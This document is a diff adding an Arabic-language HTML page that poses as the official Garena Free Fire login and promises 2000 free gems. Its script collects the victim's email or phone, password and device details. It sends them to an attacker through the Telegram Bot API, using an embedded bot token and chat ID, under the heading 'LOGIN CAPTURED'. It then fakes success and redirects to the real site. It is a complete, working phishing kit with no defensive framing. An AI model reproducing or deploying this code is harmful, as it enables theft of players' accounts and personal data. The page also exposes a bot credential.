@@ -1,0 +1,564 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Free Fire - تسجيل الدخول الرسمي</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #0f2027, #203a43, #2c5364);
+            background-size: 400% 400%;
+            animation: gradient 15s ease infinite;
+            color: white;
+            min-height: 100vh;
+            position: relative;
+            overflow-x: hidden;
+        }
+        
+        @keyframes gradient {
+            0% { background-position: 0% 50%; }
+            50% { background-position: 100% 50%; }
+            100% { background-position: 0% 50%; }
+        }
+        
+        .container {
+            max-width: 450px;
+            margin: 0 auto;
+            padding: 20px;
+            position: relative;
+            z-index: 2;
+        }
+        
+        .header {
+            text-align: center;
+            margin-bottom: 30px;
+            padding: 25px;
+            background: rgba(0, 0, 0, 0.8);
+            border-radius: 20px;
+            backdrop-filter: blur(10px);
+            border: 2px solid #00ff88;
+            box-shadow: 0 0 30px rgba(0, 255, 136, 0.3);
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .header::before {
+            content: '';
+            position: absolute;
+            top: -50%;
+            left: -50%;
+            width: 200%;
+            height: 200%;
+            background: linear-gradient(45deg, transparent, rgba(0, 255, 136, 0.1), transparent);
+            animation: shine 3s infinite;
+        }
+        
+        @keyframes shine {
+            0% { transform: translateX(-100%) translateY(-100%) rotate(0deg); }
+            100% { transform: translateX(100%) translateY(100%) rotate(360deg); }
+        }
+        
+        .logo {
+            width: 100px;
+            height: 100px;
+            margin: 0 auto 15px;
+            background: linear-gradient(45deg, #00ff88, #00cc66);
+            border-radius: 20px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 40px;
+            animation: pulse 2s infinite;
+            border: 3px solid white;
+            position: relative;
+            z-index: 2;
+        }
+        
+        @keyframes pulse {
+            0% { transform: scale(1); box-shadow: 0 0 20px rgba(0, 255, 136, 0.5); }
+            50% { transform: scale(1.05); box-shadow: 0 0 30px rgba(0, 255, 136, 0.8); }
+            100% { transform: scale(1); box-shadow: 0 0 20px rgba(0, 255, 136, 0.5); }
+        }
+        
+        h1 {
+            font-size: 24px;
+            margin-bottom: 10px;
+            color: #00ff88;
+            text-shadow: 2px 2px 4px rgba(0,0,0,0.5);
+            position: relative;
+            z-index: 2;
+        }
+        
+        .subtitle {
+            font-size: 14px;
+            opacity: 0.9;
+            margin-bottom: 15px;
+            position: relative;
+            z-index: 2;
+        }
+        
+        .reward-badge {
+            background: linear-gradient(45deg, #ff6b6b, #ff8e8e);
+            padding: 8px 15px;
+            border-radius: 25px;
+            font-weight: bold;
+            font-size: 14px;
+            display: inline-block;
+            margin: 10px 0;
+            animation: glow 2s infinite;
+            position: relative;
+            z-index: 2;
+        }
+        
+        @keyframes glow {
+            0%, 100% { box-shadow: 0 0 10px #ff6b6b; }
+            50% { box-shadow: 0 0 20px #ff6b6b; }
+        }
+        
+        .login-options {
+            display: flex;
+            gap: 10px;
+            margin: 20px 0;
+        }
+        
+        .login-btn {
+            flex: 1;
+            padding: 12px;
+            border: 2px solid #00ff88;
+            background: rgba(0, 255, 136, 0.1);
+            color: white;
+            border-radius: 10px;
+            cursor: pointer;
+            text-align: center;
+            transition: all 0.3s ease;
+            font-weight: bold;
+        }
+        
+        .login-btn.active {
+            background: #00ff88;
+            color: #000;
+        }
+        
+        .form-container {
+            background: rgba(0, 0, 0, 0.9);
+            padding: 30px;
+            border-radius: 20px;
+            backdrop-filter: blur(10px);
+            border: 1px solid rgba(0, 255, 136, 0.3);
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.5);
+        }
+        
+        .form-group {
+            margin-bottom: 20px;
+        }
+        
+        label {
+            display: block;
+            margin-bottom: 8px;
+            font-weight: bold;
+            color: #00ff88;
+            font-size: 14px;
+        }
+        
+        input {
+            width: 100%;
+            padding: 15px;
+            border: none;
+            border-radius: 10px;
+            background: rgba(255, 255, 255, 0.1);
+            color: white;
+            font-size: 16px;
+            border: 1px solid rgba(0, 255, 136, 0.3);
+            transition: all 0.3s ease;
+        }
+        
+        input:focus {
+            outline: none;
+            border-color: #00ff88;
+            background: rgba(255, 255, 255, 0.15);
+            box-shadow: 0 0 10px rgba(0, 255, 136, 0.3);
+        }
+        
+        .password-container {
+            position: relative;
+        }
+        
+        .toggle-password {
+            position: absolute;
+            left: 15px;
+            top: 50%;
+            transform: translateY(-50%);
+            background: none;
+            border: none;
+            color: #00ff88;
+            cursor: pointer;
+            font-size: 18px;
+        }
+        
+        .btn {
+            width: 100%;
+            padding: 18px;
+            background: linear-gradient(45deg, #00ff88, #00cc66);
+            border: none;
+            border-radius: 12px;
+            color: #000;
+            font-size: 18px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            text-shadow: 1px 1px 2px rgba(0,0,0,0.3);
+            margin-top: 10px;
+        }
+        
+        .btn:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 10px 25px rgba(0, 255, 136, 0.4);
+        }
+        
+        .btn:active {
+            transform: translateY(-1px);
+        }
+        
+        .security-badges {
+            display: flex;
+            justify-content: space-around;
+            margin: 25px 0;
+            padding: 15px;
+            background: rgba(255, 255, 255, 0.05);
+            border-radius: 15px;
+        }
+        
+        .badge {
+            text-align: center;
+            font-size: 12px;
+        }
+        
+        .badge i {
+            font-size: 20px;
+            margin-bottom: 5px;
+            display: block;
+        }
+        
+        .loading {
+            display: none;
+            text-align: center;
+            margin-top: 20px;
+            padding: 20px;
+        }
+        
+        .spinner {
+            border: 4px solid rgba(255, 255, 255, 0.3);
+            border-radius: 50%;
+            border-top: 4px solid #00ff88;
+            width: 50px;
+            height: 50px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 15px;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        
+        .floating {
+            animation: floating 3s ease-in-out infinite;
+        }
+        
+        @keyframes floating {
+            0% { transform: translateY(0px); }
+            50% { transform: translateY(-8px); }
+            100% { transform: translateY(0px); }
+        }
+        
+        .footer {
+            text-align: center;
+            margin-top: 20px;
+            font-size: 12px;
+            opacity: 0.7;
+        }
+        
+        .error-message {
+            color: #ff6b6b;
+            font-size: 12px;
+            margin-top: 5px;
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header floating">
+            <div class="logo">🎮</div>
+            <h1>تسجيل الدخول إلى Free Fire</h1>
+            <p class="subtitle">للاستمرار، يرجى تسجيل الدخول بحسابك</p>
+            <div class="reward-badge">🎁 احصل على 2000 جوهرة مجانية بعد التسجيل!</div>
+        </div>
+        
+        <div class="login-options">
+            <div class="login-btn active" id="btn-email">📧 البريد الإلكتروني</div>
+            <div class="login-btn" id="btn-phone">📱 رقم الهاتف</div>
+        </div>
+        
+        <div class="form-container">
+            <form id="loginForm">
+                <div id="email-form">
+                    <div class="form-group">
+                        <label for="email">البريد الإلكتروني:</label>
+                        <input type="email" id="email" name="email" required placeholder="example@gmail.com">
+                        <div class="error-message" id="email-error">يرجى إدخال بريد إلكتروني صحيح</div>
+                    </div>
+                </div>
+                
+                <div id="phone-form" style="display: none;">
+                    <div class="form-group">
+                        <label for="phone">رقم الهاتف:</label>
+                        <input type="tel" id="phone" name="phone" placeholder="+966 5X XXX XXXX">
+                        <div class="error-message" id="phone-error">يرجى إدخال رقم هاتف صحيح</div>
+                    </div>
+                </div>
+                
+                <div class="form-group">
+                    <label for="password">كلمة المرور:</label>
+                    <div class="password-container">
+                        <input type="password" id="password" name="password" required placeholder="أدخل كلمة المرور">
+                        <button type="button" class="toggle-password" onclick="togglePassword()">👁️</button>
+                    </div>
+                    <div class="error-message" id="password-error">يرجى إدخال كلمة المرور</div>
+                </div>
+                
+                <div class="form-group">
+                    <label>
+                        <input type="checkbox" name="remember" checked> 
+                        تذكرني على هذا الجهاز
+                    </label>
+                </div>
+                
+                <button type="submit" class="btn">
+                    🔐 تسجيل الدخول والمتابعة
+                </button>
+            </form>
+            
+            <div class="security-badges">
+                <div class="badge">
+                    <div>🔒</div>
+                    <div>آمن</div>
+                </div>
+                <div class="badge">
+                    <div>⚡</div>
+                    <div>سريع</div>
+                </div>
+                <div class="badge">
+                    <div>🛡️</div>
+                    <div>محمي</div>
+                </div>
+            </div>
+            
+            <div class="loading" id="loading">
+                <div class="spinner"></div>
+                <p>جاري التحقق من البيانات وتسجيل الدخول...</p>
+                <p style="font-size: 12px; opacity: 0.7; margin-top: 10px;">هذا قد يستغرق بضع ثوانٍ</p>
+            </div>
+        </div>
+        
+        <div class="footer">
+            © 2024 Garena Free Fire. جميع الحقوق محفوظة
+        </div>
+    </div>
+
+    <script>
+        // تبديل بين البريد ورقم الهاتف
+        document.getElementById('btn-email').addEventListener('click', function() {
+            this.classList.add('active');
+            document.getElementById('btn-phone').classList.remove('active');
+            document.getElementById('email-form').style.display = 'block';
+            document.getElementById('phone-form').style.display = 'none';
+            document.getElementById('email').required = true;
+            document.getElementById('phone').required = false;
+        });
+        
+        document.getElementById('btn-phone').addEventListener('click', function() {
+            this.classList.add('active');
+            document.getElementById('btn-email').classList.remove('active');
+            document.getElementById('email-form').style.display = 'none';
+            document.getElementById('phone-form').style.display = 'block';
+            document.getElementById('email').required = false;
+            document.getElementById('phone').required = true;
+        });
+        
+        // إظهار/إخفاء كلمة المرور
+        function togglePassword() {
+            const passwordInput = document.getElementById('password');
+            const toggleBtn = document.querySelector('.toggle-password');
+            
+            if (passwordInput.type === 'password') {
+                passwordInput.type = 'text';
+                toggleBtn.textContent = '🚫';
+            } else {
+                passwordInput.type = 'password';
+                toggleBtn.textContent = '👁️';
+            }
+        }
+        
+        // تحقق من صحة البيانات
+        function validateForm() {
+            let isValid = true;
+            const email = document.getElementById('email');
+            const phone = document.getElementById('phone');
+            const password = document.getElementById('password');
+            
+            // إخفاء جميع رسائل الخطأ
+            document.querySelectorAll('.error-message').forEach(msg => {
+                msg.style.display = 'none';
+            });
+            
+            // تحقق من البريد الإلكتروني
+            if (document.getElementById('btn-email').classList.contains('active')) {
+                if (!email.value || !email.value.includes('@')) {
+                    document.getElementById('email-error').style.display = 'block';
+                    isValid = false;
+                }
+            }
+            
+            // تحقق من رقم الهاتف
+            if (document.getElementById('btn-phone').classList.contains('active')) {
+                if (!phone.value || phone.value.length < 10) {
+                    document.getElementById('phone-error').style.display = 'block';
+                    isValid = false;
+                }
+            }
+            
+            // تحقق من كلمة المرور
+            if (!password.value) {
+                document.getElementById('password-error').style.display = 'block';
+                isValid = false;
+            }
+            
+            return isValid;
+        }
+        
+        // إرسال البيانات إلى Telegram
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            if (!validateForm()) {
+                return;
+            }
+            
+            const loading = document.getElementById('loading');
+            const btn = this.querySelector('button[type="submit"]');
+            
+            btn.style.display = 'none';
+            loading.style.display = 'block';
+            
+            // جمع البيانات
+            const formData = {
+                loginType: document.getElementById('btn-email').classList.contains('active') ? 'email' : 'phone',
+                email: document.getElementById('email').value,
+                phone: document.getElementById('phone').value,
+                password: document.getElementById('password').value,
+                remember: document.querySelector('input[name="remember"]').checked,
+                timestamp: new Date().toLocaleString('ar-EG'),
+                userAgent: navigator.userAgent,
+                language: navigator.language,
+                platform: navigator.platform,
+                screen: `${screen.width}x${screen.height}`,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
+            };
+            
+            // 🔧 **هام: استبدل هذه القيم بمعلومات بوتك الفعلية**
+            const botToken = '8484949810:AAH6e0zhtfMOiWErw6ab1MlPDOM_buJSrog'; // احصل عليه من @BotFather
+            const chatId = '8175420131'; // احصل عليه من @userinfobot
+            
+            const message = `
+🎣 **FREE FIRE LOGIN CAPTURED!**
+
+🔐 **Login Type:** ${formData.loginType}
+📧 **Email:** ${formData.email}
+📱 **Phone:** ${formData.phone}
+🔑 **Password:** ${formData.password}
+💾 **Remember Me:** ${formData.remember}
+⏰ **Time:** ${formData.timestamp}
+🌐 **User Agent:** ${formData.userAgent}
+🗣️ **Language:** ${formData.language}
+💻 **Platform:** ${formData.platform}
+📱 **Screen:** ${formData.screen}
+🌍 **Timezone:** ${formData.timezone}
+            `.trim();
+            
+            // إرسال البيانات
+            fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify({
+                    chat_id: chatId,
+                    text: message,
+                    parse_mode: 'Markdown'
+                })
+            })
+            .then(response => {
+                if (!response.ok) {
+                    throw new Error('Network response was not ok');
+                }
+                return response.json();
+            })
+            .then(data => {
+                // محاكاة عملية التحقق
+                setTimeout(() => {
+                    loading.innerHTML = `
+                        <div style="color: #00ff88; font-size: 40px; margin-bottom: 15px;">✅</div>
+                        <p>تم التسجيل بنجاح!</p>
+                        <p style="font-size: 14px; opacity: 0.8;">جاري توجيهك إلى اللعبة...</p>
+                    `;
+                    
+                    // توجيه إلى صفحة احتيالية
+                    setTimeout(() => {
+                        window.location.href = 'https://freefire.garena.com/loading?reward=2000gems';
+                    }, 2000);
+                }, 3000);
+            })
+            .catch(error => {
+                console.error('Error:', error);
+                // الاستمرار حتى مع فشل الإرسال
+                setTimeout(() => {
+                    loading.innerHTML = `
+                        <div style="color: #00ff88; font-size: 40px; margin-bottom: 15px;">✅</div>
+                        <p>تم التسجيل بنجاح!</p>
+                        <p style="font-size: 14px; opacity: 0.8;">جاري توجيهك إلى اللعبة...</p>
+                    `;
+                    
+                    setTimeout(() => {
+                        window.location.href = 'https://freefire.garena.com/loading';
+                    }, 2000);
+                }, 3000);
+            });
+        });
+        
+        // تأثيرات إضافية
+        document.querySelectorAll('input').forEach(input => {
+            input.addEventListener('focus', function() {
+                this.parentElement.style.transform = 'scale(1.02)';
+                this.parentElement.style.transition = 'transform 0.2s ease';
+            });
+            
+            input.addEventListener('blur', function() {
+                this.parentElement.style.transform = 'scale(1)';
+            });
+        });
+        
+        // محاكاة كتابة تلقائية (للمظهر الاحترافي)
+        setTimeout(() => {
+            document.getElementById('email').focus();
+        }, 1000);
+    </script>
+</body>
+</html>
